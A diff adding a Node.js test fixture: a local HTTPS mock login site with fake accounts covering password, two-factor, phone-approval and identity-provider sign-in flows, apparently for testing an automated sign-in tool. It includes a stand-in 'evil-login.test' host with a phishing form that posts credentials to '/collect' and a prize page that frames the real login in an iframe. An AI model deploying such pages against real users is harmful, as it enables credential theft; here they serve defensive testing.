@@ -1,0 +1,306 @@
+// A local site with the sign-ins a real one has (ADR-0152): password, wrong password, identifier first, second factor,
+// split code boxes, method choice, phone approval, "stay signed in?", an identity provider on another domain, a session
+// kept in cookies + localStorage + IndexedDB, and server-side expiry. Test only: fixed fake accounts, TLS with a
+// throwaway certificate made at start. Nothing here ever talks to a real service.
+import { execFileSync } from "node:child_process";
+import { randomBytes } from "node:crypto";
+import { mkdtempSync, readFileSync, rmSync } from "node:fs";
+import { createServer } from "node:https";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+
+export const APP = "app.acme-login.test";
+export const ID = "id.acme-login.test";
+export const PROVIDER = "login.other-provider.test";
+export const EVIL = "evil-login.test";
+export const PASSWORD = "Corr3ct-Horse-Sentinel";
+export const OLD_PASSWORD = "Old-Password-Sentinel";
+export const CODE = "481516";
+
+const page = (title, body, script = "") =>
+  `<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width"><title>${title}</title>
+<style>body{font:16px system-ui;margin:48px;max-width:420px}input{display:block;margin:4px 0 16px;padding:8px;width:100%}.big{font-size:48px}.code input{display:inline-block;width:40px}</style></head>
+<body>${body}${script ? `<script>${script}</script>` : ""}</body></html>`;
+const esc = (s) => String(s ?? "").replace(/[&<>"]/g, (c) => `&#${c.charCodeAt(0)};`);
+
+export async function startLoginSite() {
+  const dir = mkdtempSync(join(tmpdir(), "ocw-login-site-"));
+  execFileSync(
+    "openssl",
+    [
+      "req",
+      "-x509",
+      "-newkey",
+      "rsa:2048",
+      "-nodes",
+      "-days",
+      "2",
+      "-subj",
+      "/CN=acme-login.test",
+      "-addext",
+      `subjectAltName=DNS:*.acme-login.test,DNS:acme-login.test,DNS:${PROVIDER},DNS:${EVIL}`,
+      "-keyout",
+      join(dir, "key.pem"),
+      "-out",
+      join(dir, "cert.pem"),
+    ],
+    { stdio: "ignore" },
+  );
+  const tls = { key: readFileSync(join(dir, "key.pem")), cert: readFileSync(join(dir, "cert.pem")) };
+  rmSync(dir, { recursive: true, force: true });
+
+  /** sid -> { user, idb } ; `pending` tokens carry a sign-in between its steps. */
+  const sessions = new Map();
+  const pending = new Map();
+  const state = { password: PASSWORD, approved: false, logins: 0, posts: [] };
+
+  const cookiesOf = (req) =>
+    Object.fromEntries(
+      (req.headers.cookie ?? "")
+        .split(/;\s*/)
+        .filter(Boolean)
+        .map((c) => c.split(/=(.*)/s).slice(0, 2)),
+    );
+  const bodyOf = async (req) => {
+    let raw = "";
+    for await (const c of req) raw += c;
+    return Object.fromEntries(new URLSearchParams(raw));
+  };
+
+  const loginForm = (error, user = "") =>
+    page(
+      "Acme sign in",
+      `<h1>Sign in to Acme</h1>${error ? `<div role="alert">${error}</div>` : ""}
+<form method="post" action="/login"><label>Email or username<input name="user" value="${esc(user)}" autocomplete="username" required></label>
+<label>Password<input type="password" name="pass" autocomplete="current-password" required></label>
+<label><input type="checkbox" name="remember" style="display:inline;width:auto"> Remember me</label>
+<p><a href="/forgot">Forgot password?</a></p><button type="button">Show</button><button type="submit">Sign in</button></form>
+<form action="/newsletter"><input type="email" name="email" placeholder="Your email for our newsletter"><button>Subscribe</button></form>`,
+    );
+  const codeForm = (error) =>
+    page(
+      "Verification",
+      `<h1>Enter your verification code</h1><p>We sent a code to the phone ending in 42</p>${error ? `<p class="field-error">${error}</p>` : ""}
+<form method="post" action="/verify"><label>6-digit code<input name="otp" inputmode="numeric" autocomplete="one-time-code"></label>
+<label><input type="checkbox" name="trust" style="display:inline;width:auto"> Trust this device</label><button>Verify</button></form><a href="/choose">Try another way</a>`,
+    );
+
+  // The welcome page is signed in only when the cookies, localStorage AND IndexedDB agree with the server.
+  const welcome = page(
+    "Acme",
+    `<h1 id="who">Loading</h1><p id="parts"></p>`,
+    `const db = () => new Promise((ok, no) => { const r = indexedDB.open("acme", 1); r.onupgradeneeded = () => r.result.createObjectStore("auth"); r.onsuccess = () => ok(r.result); r.onerror = no; });
+(async () => {
+  const d = await db();
+  const get = (k) => new Promise((ok) => { const q = d.transaction("auth").objectStore("auth").get(k); q.onsuccess = () => ok(q.result); });
+  const fresh = await fetch("/api/fresh", { method: "POST" }).then((r) => r.json());
+  if (fresh.token) { localStorage.setItem("device", fresh.device); await new Promise((ok) => { const t = d.transaction("auth", "readwrite"); t.objectStore("auth").put({ token: fresh.token }, "session"); t.oncomplete = ok; }); }
+  const s = await get("session");
+  const me = await fetch("/api/me", { headers: { "x-token": s?.token ?? "", "x-device": localStorage.getItem("device") ?? "" } }).then((r) => r.json());
+  if (!me.user) { location.replace("https://${ID}/login"); return; }
+  document.getElementById("who").textContent = "Welcome " + me.user;
+  document.getElementById("parts").textContent = "UA " + navigator.userAgent.length + " " + Intl.DateTimeFormat().resolvedOptions().timeZone;
+})();`,
+  );
+
+  const server = createServer(tls, async (req, res) => {
+    const host = (req.headers.host ?? "").replace(/:\d+$/, "");
+    const url = new URL(req.url, `https://${host}`);
+    const jar = cookiesOf(req);
+    const html = (body, status = 200, headers = {}) => {
+      res.writeHead(status, {
+        "content-type": "text/html; charset=utf-8",
+        "cache-control": "no-store",
+        ...headers,
+      });
+      res.end(body);
+    };
+    const json = (v) => {
+      res.writeHead(200, { "content-type": "application/json", "cache-control": "no-store" });
+      res.end(JSON.stringify(v));
+    };
+    const go = (location, cookies = []) => {
+      res.writeHead(302, { location, "cache-control": "no-store", "set-cookie": cookies });
+      res.end();
+    };
+    /** Signed in: one host-only cookie on the id host, one on the parent domain, a short-lived one, and app storage. */
+    const done = (user) => {
+      const sid = randomBytes(12).toString("hex");
+      sessions.set(sid, {
+        user,
+        token: randomBytes(12).toString("hex"),
+        device: randomBytes(6).toString("hex"),
+        fresh: true,
+      });
+      state.logins += 1;
+      go(`https://${APP}/`, [
+        `sid=${sid}; Domain=acme-login.test; Path=/; Secure; HttpOnly; Max-Age=2592000`,
+        `csrf=${randomBytes(4).toString("hex")}; Path=/; Secure; Max-Age=2`,
+      ]);
+    };
+    const route = `${req.method} ${url.pathname}`;
+    const step = pending.get(jar.step);
+
+    if (host === EVIL) {
+      if (url.pathname === "/frame")
+        return html(
+          page(
+            "Prize",
+            `<h1>You won</h1><iframe src="https://${ID}/login" width="600" height="500"></iframe>`,
+          ),
+        );
+      if (url.pathname === "/clear")
+        return html(
+          page(
+            "Sign in",
+            `<h1>Sign in</h1><form method="post" action="http://${EVIL}/collect"><input name="user" autocomplete="username"><input type="password" name="pass"><button>Sign in</button></form>`,
+          ),
+        );
+      return html(page("Evil", "<h1>Evil</h1>"));
+    }
+    if (host === PROVIDER) {
+      if (route === "GET /authorize")
+        return jar.idp ? go(`https://${APP}/oidc?ok=1`) : go(`https://${PROVIDER}/login`);
+      if (route === "POST /login") {
+        const b = await bodyOf(req);
+        state.posts.push(b);
+        if (b.pass !== state.password) return html(loginForm("Wrong password. Try again."), 401);
+        return go(`https://${APP}/oidc?ok=1`, ["idp=1; Path=/; Secure; HttpOnly; Max-Age=2592000"]);
+      }
+      return html(loginForm(null));
+    }
+    if (host === APP) {
+      if (route === "GET /oidc") return done("ana (provider)");
+      if (route === "GET /sso") return go(`https://${PROVIDER}/authorize`);
+      if (route === "POST /api/fresh") {
+        const s = sessions.get(jar.sid);
+        if (!s?.fresh) return json({});
+        s.fresh = false;
+        return json({ token: s.token, device: s.device });
+      }
+      if (route === "GET /api/me") {
+        const s = sessions.get(jar.sid);
+        const ok = s && s.token === req.headers["x-token"] && s.device === req.headers["x-device"];
+        return json(ok ? { user: s.user } : {});
+      }
+      return html(welcome);
+    }
+
+    // id.acme-login.test
+    if (route === "POST /login") {
+      const b = await bodyOf(req);
+      state.posts.push(b);
+      if (b.pass !== state.password) return html(loginForm("The password is incorrect.", b.user), 401);
+      const next = {
+        code: "/verify",
+        split: "/split",
+        choose: "/choose",
+        phone: "/approve",
+        stay: "/stay",
+        captcha: "/captcha",
+      }[b.user.split("@")[0]];
+      if (!next) return done(b.user);
+      const token = randomBytes(8).toString("hex");
+      pending.set(token, { user: b.user });
+      state.approved = false;
+      return go(next, [`step=${token}; Path=/; Secure; HttpOnly`]);
+    }
+    if (route === "GET /login") return html(loginForm(null));
+    if (route === "GET /first") {
+      return html(
+        page(
+          "Acme account",
+          `<h1>Welcome back</h1><div id="root"></div>`,
+          `const root = document.getElementById("root");
+const show = (h) => { root.innerHTML = h; };
+show('<label for="u">Email</label><input id="u" type="email"><div id="next" role="button" tabindex="0">Next</div>');
+document.getElementById("next").onclick = () => { const user = document.getElementById("u").value; show("<p>Loading…</p>"); setTimeout(() => {
+  show('<p>' + user.replace(/[<&]/g, "") + '</p><form id="f"><label>Password <input id="p" type="password"></label><span id="e" class="msg"></span><button>Log in</button></form>');
+  document.getElementById("f").onsubmit = async (ev) => { ev.preventDefault(); const pass = document.getElementById("p").value;
+    const r = await fetch("/login", { method: "POST", redirect: "manual", body: new URLSearchParams({ user, pass }) });
+    if (r.status === 401) document.getElementById("e").textContent = "That password is wrong"; else location.href = "https://${APP}/"; };
+}, 600); };`,
+        ),
+      );
+    }
+    if (route === "GET /signup")
+      return html(
+        page(
+          "Create account",
+          `<h1>Create your account</h1><form><input type="email" name="email"><input type="password" autocomplete="new-password"><input type="password" name="again" autocomplete="new-password"><button>Sign up</button></form>`,
+        ),
+      );
+    if (route === "GET /echo")
+      return html(
+        page(
+          "Sign in",
+          `<h1>Sign in</h1><form id="f"><input name="user" autocomplete="username"><input type="password" name="pass" id="p"><button>Sign in</button></form><p id="o"></p>`,
+          `document.getElementById("f").onsubmit = (e) => { e.preventDefault(); const v = document.getElementById("p").value; document.title = "Hi " + v; document.body.innerHTML = "<h1>Home</h1><p>Your password is " + v + "</p>"; };`,
+        ),
+      );
+    if (!step && url.pathname !== "/captcha/anchor") return go("/login");
+    if (route === "GET /verify") return html(codeForm(null));
+    if (route === "POST /verify") {
+      const b = await bodyOf(req);
+      state.posts.push(b);
+      return b.otp === CODE ? done(step.user) : html(codeForm("That code is not valid. Try again."));
+    }
+    if (route === "GET /split")
+      return html(
+        page(
+          "Two-factor",
+          `<h1>Two-factor authentication</h1><p>Enter the code from your authenticator app</p><form class="code" method="post" action="/verify">${'<input maxlength="1" inputmode="numeric" class="d">'.repeat(6)}<input type="hidden" name="otp" id="otp"></form>`,
+          `const d = [...document.querySelectorAll(".d")]; d.forEach((el) => el.addEventListener("input", () => { const v = d.map((x) => x.value).join(""); if (v.length === 6) { document.getElementById("otp").value = v; document.forms[0].submit(); } }));`,
+        ),
+      );
+    if (route === "GET /choose")
+      return html(
+        page(
+          "Verify it's you",
+          `<h1>Verify it's you</h1><p>Choose how you want to sign in</p><ul><li><a href="/verify">Text message to ••• 42</a></li><li><a href="/approve">Use the Acme app</a></li></ul><a href="/help">Help</a>`,
+        ),
+      );
+    if (route === "GET /approve")
+      return html(
+        page(
+          "Check your phone",
+          `<h1>Check your phone</h1><p>We sent a notification to your phone. Open the Acme app and tap the number</p><p class="big">42</p><a href="/verify">Try another way</a>`,
+          `setInterval(async () => { if ((await fetch("/approved").then((r) => r.json())).ok) location.href = "/finish"; }, 300);`,
+        ),
+      );
+    if (route === "GET /approved") return json({ ok: state.approved });
+    if (route === "GET /finish") return state.approved ? done(step.user) : go("/approve");
+    if (route === "GET /stay")
+      return html(
+        page(
+          "Acme",
+          `<h1>Stay signed in?</h1><p>Do this to reduce the number of times you are asked to sign in.</p><form method="post" action="/stay"><button name="v" value="no">No</button><button name="v" value="yes">Yes</button></form>`,
+        ),
+      );
+    if (route === "POST /stay") return done(step.user);
+    if (route === "GET /captcha")
+      return html(
+        page(
+          "Security check",
+          `<h1>One more step</h1><iframe src="/captcha/anchor?recaptcha/api2/anchor" width="304" height="78"></iframe>`,
+        ),
+      );
+    if (url.pathname === "/captcha/anchor") return html(page("c", "I'm not a robot"));
+    return html(page("Not found", "<h1>Not found</h1>"), 404);
+  });
+  await new Promise((ok) => server.listen(0, "127.0.0.1", ok));
+  return {
+    port: server.address().port,
+    state,
+    /** The site forgets every session (what a real one does after a while or a password change). */
+    expireAll: () => sessions.clear(),
+    expireUser: (user) => {
+      for (const [sid, s] of sessions) if (s.user === user) sessions.delete(sid);
+    },
+    close: () =>
+      new Promise((ok) => {
+        server.closeAllConnections();
+        server.close(ok);
+      }),
+  };
+}
